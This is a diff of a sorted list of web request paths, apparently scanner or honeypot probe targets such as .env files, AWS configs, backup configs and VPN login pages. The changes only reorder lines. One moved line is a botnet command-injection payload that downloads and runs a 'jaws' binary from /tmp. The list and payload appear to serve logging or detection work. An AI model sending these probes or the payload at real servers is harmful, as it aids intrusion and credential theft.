@@ -242,8 +242,8 @@ twilio.env
 aaa9
 wp-config.php.bak
 .env.production.local
-.env.dist
 Bin/ScreenConnect.ClientSetup.msi?e=Access&y=Guest
+.env.dist
 aab8
 +CSCOE+/logon.html
 .aws/config
@@ -464,6 +464,7 @@ config.php~
 docker-compose/.env
 ecosystem.config.js
 logon/LogonPoint/tmindex.html
+owa/auth/x.js
 server-status
 server/.env.local
 service-account.json
@@ -482,7 +483,6 @@ app/config/.env
 compose/.env
 config.php.old
 current/.env
-owa/auth/x.js
 register
 .env.new
 .env_backup
@@ -901,6 +901,7 @@ runtime-env.js
 script/.env
 scripts/.env
 server/.env.production
+shell?cd+/tmp;rm_DEFANGED+*;wget+127.0.0.1/jaws;sh+/tmp/jaws
 two-factor-challenge
 user/.env.staging
 vendor/laravel/.env
@@ -1060,7 +1061,6 @@ s3/.env.bak
 s3/bucket.env
 s3cmd.ini
 settings.xml
-shell?cd+/tmp;rm_DEFANGED+*;wget+127.0.0.1/jaws;sh+/tmp/jaws
 sites/.env
 src/config.js
 ssl.key
@@ -1084,6 +1084,7 @@ wordpress/wp-login.php
 wp-json
 wp/wp-login.php
 www.baidu.com:443
+www.cloudflare.com:443
 xml/info.xml
 .claude/settings.json
 .drone.yml
@@ -1670,7 +1671,6 @@ webportal.cgi
 webui/.env
 wp/.env
 wrangler.toml
-www.cloudflare.com:443
 xml
 xmldata?item=all
 ztp/cgi-bin/handler
